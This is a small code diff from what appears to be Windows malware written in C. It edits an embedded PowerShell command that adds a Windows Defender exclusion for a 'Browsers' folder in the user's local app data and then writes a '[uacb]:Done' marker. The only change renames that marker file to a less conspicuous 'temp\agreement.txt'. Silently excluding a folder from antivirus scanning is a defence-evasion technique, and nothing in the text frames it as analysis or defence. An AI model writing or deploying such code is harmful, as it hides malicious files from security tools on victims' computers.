@@ -102,7 +102,7 @@ void entry(void) {
     WCHAR commandLine[] = L"powershell.exe -NoLogo -NoExit -Command "
         L"\"$ErrorActionPreference = 'Stop'; "
         L"Add-MpPreference -ExclusionPath (Join-Path $env:LOCALAPPDATA 'Browsers'); "
-        "if ($?) { Add-Content -Path (Join-Path $env:LOCALAPPDATA 'Browsers\\logs.txt') -Value '[uacb]:Done' }\"";
+        "if ($?) { Add-Content -Path (Join-Path $env:LOCALAPPDATA 'Browsers\\temp\\agreement.txt') -Value '[uacb]:Done' }\"";
     WCHAR desktop[] = L"winsta0\\default";
     WCHAR title[TITLE_CAPACITY];
     DWORD integrityRid;
